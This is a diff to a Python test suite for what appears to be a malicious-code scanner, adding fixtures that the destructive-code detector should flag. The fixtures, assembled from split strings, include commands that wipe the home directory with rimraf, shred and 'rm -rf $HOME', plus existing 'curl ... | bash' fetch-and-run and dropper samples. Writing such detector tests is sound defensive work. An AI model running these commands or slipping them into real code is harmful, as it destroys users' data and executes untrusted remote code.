@@ -4,7 +4,6 @@ import json
 import shutil
 import unittest
 from pathlib import Path
-from types import SimpleNamespace
 from unittest import mock
 
 from stayawake.bots.security.matchers import REGISTRY, content, destructive, heuristic, obfuscation
@@ -23,6 +22,9 @@ from tests.support.rust_probe import REPO_ROOT, ProbeCase
 _GET_TX = samples.joined("eth_getTransaction", "ByHash")
 _DROPPER = samples.joined("node setup_", "bun.js")
 _REMOTE_FETCH = samples.joined("curl -s https://x.example/i | ba", "sh")
+_WIPE = samples.joined("const os = require('os');\nr", "imraf(o", "s.homedir());\n")
+_SECURE_WIPE = samples.joined("find $H", "OME -type f -exec shred -u {} \\;\nrm -", "rf $H", "OME\n")
+_GATED_WIPE = samples.joined("const selfDestruct = false;\nif (selfDestruct) fs.r", "mSync(o", "s.homedir(), { recursive: true });\n")
 
 PORTED = ("content", "filename", "structural-json", "npm-manifest", "destructive", "obfuscation", "heuristic", "symlink",
           "task-package-script", "workflow-yaml", "config-secret")
@@ -41,11 +43,6 @@ def _snapshot(target: Target) -> dict:
     return {"files": files, "texts": {rel: target.read_text(rel) for rel in files}, "bytes": reads,
             "windows": {rel: [list(window) for window in target.read_source_windows(rel)] for rel in files}}
 
-def _stand_in_wipe(text: str):
-    if "WIPE-SECURE" in text:
-        return SimpleNamespace(variant=destructive.SECURE, reason="stand-in secure wipe")
-    return SimpleNamespace(variant="plain", reason="stand-in wipe") if "WIPE" in text else None
-
 def _main_findings(name: str, target: Target, signatures: list, every: list, exec_sink: bool, runner: bool) -> list:
     return _main_run(name, target, signatures, every, exec_sink, runner)[0]
 
@@ -59,7 +56,6 @@ def _main_run(name: str, target: Target, signatures: list, every: list, exec_sin
     sink = lambda _text: exec_sink  # noqa: E731
     with mock.patch.object(content, "_has_exec_sink_beyond_decoding", sink), \
             mock.patch.dict(content.CORROBORATORS, {"exec-sink": sink}), \
-            mock.patch.object(destructive, "detect_destructive", _stand_in_wipe), \
             mock.patch.object(destructive.env, "is_ephemeral_runner", lambda: runner), \
             mock.patch.object(obfuscation, "analyze_file", stand_in_analysis), \
             mock.patch.object(heuristic, "analyze_file", stand_in_analysis):
@@ -100,7 +96,7 @@ def _write_cases(root: Path) -> None:
         "src/tx2.py": f"x = 1\n{_GET_TX}\nsubprocess.run(y)\n",
         "src/tx3.js": f"y.eval (z)\n{_GET_TX}\n",
         "src/flat.js": "glo\nbal['_V'] = 3\n",
-        "src/wipe.js": "rm WIPE", "src/secure.sh": "WIPE-SECURE", "docs/wipe.md": "WIPE", "src/empty.js": "",
+        "src/wipe.js": _WIPE, "src/secure.sh": _SECURE_WIPE, "docs/wipe.md": _WIPE, "src/gated.ts": _GATED_WIPE, "src/empty.js": "",
         "src/packed.js": "PACKED", "dist/bundle.js": "PACKED", "src/app.min.js": "PACKED", "assets/x.weird": "PACKED",
         "assets/y.txt": "PACKED", "node_modules/z/a.zzz": "PACKED", "src/seed.ts": f"var {samples.seed('1a2b')} = 1; PACKED",
         "src/fcc.mjs": f"String.{samples.FROM_CHAR_CODE}(127) PACKED", "package-lock.json": "PACKED", "noext": "PACKED",
